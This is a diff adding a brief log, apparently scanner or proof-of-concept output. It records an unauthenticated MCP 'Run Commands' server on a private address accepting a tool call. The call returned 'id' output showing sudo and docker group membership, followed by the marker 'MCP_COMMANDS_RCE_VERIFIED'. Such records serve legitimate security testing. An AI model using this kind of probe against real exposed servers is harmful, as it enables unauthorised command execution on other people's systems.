@@ -1,0 +1,4 @@
+server=Streamable HTTP MCP Server listening at http://[::]:38117/mcp |  SSE MCP Server listening at http://[::]:38117/sse
+listener=172.31.2.11:38117 initStatus=200
+init={"result":{"protocolVersion":"2025-03-26","capabilities":{"tools":{"listChanged":true},"prompts":{"listChanged":true},"completions":{}},"serverInfo":{"name":"Run Commands","version":"1.2.29"}},"jsonrpc":"2.0","id":1}
+callStatus=200 call={"result":{"isError":false,"content":[{"type":"text","text":"uid=1000(ubuntu) gid=1000(ubuntu) groups=1000(ubuntu),4(adm),24(cdrom),27(sudo),30(dip),105(lxd),987(docker)\nMCP_COMMANDS_RCE_VERIFIED","name":"STDOUT"}]},"jsonrpc":"2.0","id":2}
